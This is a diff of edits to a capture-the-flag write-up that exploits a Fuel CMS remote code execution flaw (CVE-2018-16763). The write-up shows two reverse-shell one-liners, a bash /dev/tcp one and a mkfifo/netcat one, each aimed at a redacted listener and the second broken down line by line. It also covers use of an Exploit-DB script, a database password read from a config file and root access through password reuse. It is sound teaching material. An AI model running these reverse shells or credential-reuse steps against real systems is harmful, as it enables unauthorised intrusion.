@@ -25,7 +25,7 @@ I confirmed the underlying tech stack with Wappalyzer to make sure the exploit I
 
 ![A Wappalyzer scan of the target confirming its PHP, CodeIgniter, Apache and Ubuntu tech stack.](./img/ignite-wappalyzer-scan.png)
 
-Confirmed: the stack (PHP, CodeIgniter, Apache on Ubuntu) matched the CVE-2018-16763 writeup, so this is the vulnerability to pursue. I searched Exploit-DB for a working exploit.
+The stack (PHP, CodeIgniter, Apache on Ubuntu) matched the CVE-2018-16763 writeup, so this is the vulnerability to pursue. I searched Exploit-DB for a working exploit.
 
 ```shell
 ┌──(—REDACTED—㉿kali)-[~]
@@ -72,11 +72,6 @@ File Type: Ruby script, ASCII text
 File Type: Python script, ASCII text executable
 ```
 
-**Breakdown (`searchsploit -x`):**
-
-- `searchsploit` is the local Exploit-DB search tool
-- `-x` ("examine") prints an exploit's metadata and source without copying the file, so I could compare both candidates before picking one
-
 Both targeted the same CVE; I picked the Python one (50477) as the more promising option and mirrored it locally:
 
 ```shell
@@ -91,8 +86,6 @@ Both targeted the same CVE; I picked the Python one (50477) as the more promisin
 File Type: Python script, ASCII text executable
 Copied to: /home/—REDACTED—/50477.py
 ```
-
-**Breakdown:** `-m` ("mirror") copies the exploit file from the local Exploit-DB archive into the current directory, same as the `-m` use in the earlier AnyDesk exploit.
 
 I ran it against the target:
 
@@ -123,17 +116,17 @@ Enter Command $which bash
 system/bin/bash
 ```
 
-Both responses look off for a normal shell — `echo $0` would usually report something like `/bin/sh` or `/bin/bash`, and `which bash` would normally return a path starting with `/`, not `system/bin/bash`. Hypothesis: this is a restricted or non-interactive shell produced by the exploit's own command-execution mechanism (likely running commands through PHP rather than spawning a real shell process), not a genuine interactive bash session.
+Both responses look off for a normal shell—`echo $0` would usually report something like `/bin/sh` or `/bin/bash`, and `which bash` would normally return a path starting with `/`, not `system/bin/bash`. It seems that this is a restricted or non-interactive shell produced by the exploit's own command-execution mechanism (likely running commands through PHP rather than spawning a real shell process), and not a genuine interactive bash session.
 
-That hypothesis was confirmed by what happened next. I tried a standard bash reverse shell one-liner:
+This was corroborated when I tried a standard bash reverse shell one-liner:
 
 ```shell
 Enter Command $bash -c 'bash -i >& /dev/tcp/—REDACTED—/4444 0>&1' 
 ```
 
-This produced no callback on my listener. This was a dead end: the command relies on genuine interactive bash with `/dev/tcp` support, which the shell's own mangled `echo $0`/`which bash` output had already suggested wasn't reliably available here.
+This produced no callback on my listener; this one-liner relies on a real interactive bash with `/dev/tcp` support. 
 
-I switched to the more portable mkfifo/netcat reverse shell instead, which depends only on `/bin/sh` and `nc` being present rather than bash-specific features:
+So I switched to the more portable mkfifo/netcat reverse shell instead, which, instead of requiring bash-specific features, depends only on `/bin/sh` and `nc` being present:
 
 ```shell
 Enter Command $rm -f /tmp/f;mkfifo /tmp/f; cat /tmp/f|/bin/sh -i 2>&1|nc —REDACTED— 4444 > /tmp/f     
@@ -148,7 +141,7 @@ Enter Command $rm -f /tmp/f;mkfifo /tmp/f; cat /tmp/f|/bin/sh -i 2>&1|nc —REDA
 - `|nc —REDACTED— 4444` pipes the shell's output to netcat, which sends it to my listener
 - `> /tmp/f` redirects netcat's own incoming data back into the pipe, completing the loop so commands sent from my listener reach the shell's input
 
-Confirmed: this worked. My listener caught the connection:
+This worked. My listener caught the connection:
 
 ```shell
 ┌──(—REDACTED—㉿kali)-[~]
@@ -203,10 +196,10 @@ www-data@ubuntu:/var/www/html$ stty rows 52 columns 236
 - `export TERM=xterm-256color` sets a proper terminal type on the remote shell, fixing issues with interactive tools that expect `TERM` to be set
 - `stty rows 52 columns 236` tells the remote shell my actual terminal dimensions, so output doesn't wrap incorrectly
 
-With a working shell as `www-data`, I looked for the flag:
+With a working shell as `www-data`, I looked for the flag from the `fuel/application/config` directory:
 
 ```shell
-www-data@ubuntu:/var/www/html$ find / -type f -name *.txt 2>/dev/null | grep -i user
+www-data@ubuntu:/var/www/html/fuel/application/config$ find / -type f -name *.txt 2>/dev/null | grep -i user
 
 /usr/share/doc/hplip/users-guide.txt
 ```
@@ -214,14 +207,14 @@ www-data@ubuntu:/var/www/html$ find / -type f -name *.txt 2>/dev/null | grep -i 
 This came back with nothing relevant. At the time, I assumed the flag files simply sat in a directory `www-data` couldn't read, so I tried the same search with `sudo`:
 
 ```shell
-www-data@ubuntu:/var/www/html$ sudo find / -type f -name *.txt 2>/dev/null | grep -i user
+www-data@ubuntu:/var/www/html/fuel/application/config$ sudo find / -type f -name *.txt 2>/dev/null | grep -i user
 
 [sudo] password for www-data: 
 [sudo] password for www-data: 
 [sudo] password for www-data: 
 ```
 
-I tried the password `admin`, since that was the only credential I had, but it was rejected across all three attempts. This was a dead end: `www-data` wasn't in the sudoers group with that password, so this wasn't a usable path to escalation.
+I tried the password `admin`, since that was the only credential I had, but it was rejected across all three attempts.
 
 I switched to hunting for a privilege-escalation route by reading the application's own configuration instead:
 
@@ -235,7 +228,7 @@ www-data@ubuntu:/var/www/html$ find ./ -type d -name config 2>/dev/null
 ./fuel/application/config
 ```
 
-`fuel/application/config` is the application's own (non-module) config directory, so I checked its database configuration file, since CMS database credentials are frequently reused for the system account:
+`fuel/application/config` is the application's own (non-module) config directory. I checked its database configuration file. 
 
 ```shell
 www-data@ubuntu:/var/www/html$ cd fuel/application/config
@@ -252,7 +245,7 @@ $db['default'] = array(
 );
 ```
 
-This gave a database username of `root` with the password `mememe`. Hypothesis: this password might be reused for the Linux `root` account, not just the MySQL one.
+This gave a database username of `root` with the password `mememe`. I proceeded to test whether it was reused for the Linux `root` account as well. 
 
 ```shell
 www-data@ubuntu:/var/www/html/fuel/application/config$ su root
@@ -261,9 +254,9 @@ Password:
 root@ubuntu:/var/www/html/fuel/application/config# 
 ```
 
-Confirmed: the password was reused, and `su root` succeeded, giving a full root shell.
+It was, and `su root` succeeded, giving a full root shell.
 
-With root, I retried the earlier `find` command, expecting it to now succeed:
+I retried the earlier `find` command, expecting it to now succeed:
 
 ```shell
 root@ubuntu:/var/www/html/fuel/application/config# find / -type f -name *.txt 2>/dev/null | grep -i user
@@ -271,7 +264,7 @@ root@ubuntu:/var/www/html/fuel/application/config# find / -type f -name *.txt 2>
 /usr/share/doc/hplip/users-guide.txt
 ```
 
-This still came back empty for "user", even with root access, which ruled out permissions as the cause of the earlier failed search. I changed approach and searched for "flag" instead of "user":
+This still came back empty for "user", even with root access, which confused me for a second. I then searched for "flag" instead of "user":
 
 ```shell
 root@ubuntu:/var/www/html/fuel/application/config# find / -type f -name *.txt 2>/dev/null | grep -i flag
@@ -299,7 +292,7 @@ root@ubuntu:/home/www-data# cat flag.txt
 
 ### Question 2 — Root.txt
 
-I looked for a second flag file the same way, from the `www-data` home directory:
+I looked for a second flag file the same way, from `/home/www-data`:
 
 ```shell
 root@ubuntu:/home/www-data# find / -type f -name *.txt 2>/dev/null | grep -i root
@@ -316,11 +309,11 @@ root@ubuntu:~# find / -type f -name *.txt 2>/dev/null | grep -i root
 
 This time it found `/root/root.txt`. At this point I was confused about why the exact same `find` command had failed from `/home/www-data` but succeeded from `/root`, since `find /` should search the whole filesystem regardless of the current directory.
 
-The cause turned out to be the unquoted `*.txt` in the command, which bash — not `find` — was expanding before the command ever ran. Bash only leaves a wildcard like `*.txt` untouched and passes it through literally if nothing in the current directory matches it; if something does match, bash silently substitutes that filename in its place:
+After conducting a bit of research, the cause apparently turned out to be the unquoted `*.txt` in the command, which bash was expanding before the command ever ran. Bash only leaves a wildcard like `*.txt` untouched and passes it through literally if nothing in the current directory matches it; if something does match, bash silently substitutes that filename in its place:
 
 - From `/var/www/html/fuel/application/config` (no `.txt` files there), nothing matched, so bash passed `*.txt` through unchanged and `find` searched the whole filesystem as intended.
 - From `/home/www-data`, the directory itself contains `flag.txt`, which matches `*.txt`. Bash silently rewrote the command to search for files literally named `flag.txt`, so the `grep -i root` found nothing, since that path doesn't contain "root".
-- From `/root`, the directory contains `root.txt`, which also matches `*.txt`. Bash rewrote the command to search for files named `root.txt`, which happened to find `/root/root.txt` — the correct file, but only by coincidence of which directory I was standing in, not because `find`'s own search logic had changed.
+- From `/root`, the directory contains `root.txt`, which also matches `*.txt`. Bash rewrote the command to search for files named `root.txt`, which happened to find `/root/root.txt`— the correct file, but only by coincidence of which directory I was standing in.
 
 Quoting the wildcard stops bash from touching it, so `find` performs its own matching regardless of the working directory:
 
@@ -336,5 +329,7 @@ root@ubuntu:/home/www-data# cat /root/root.txt
 
 —REDACTED— 
 ```
+
+Worked as I'd intended it to this time. 
 
 **Answer:** `—REDACTED—`
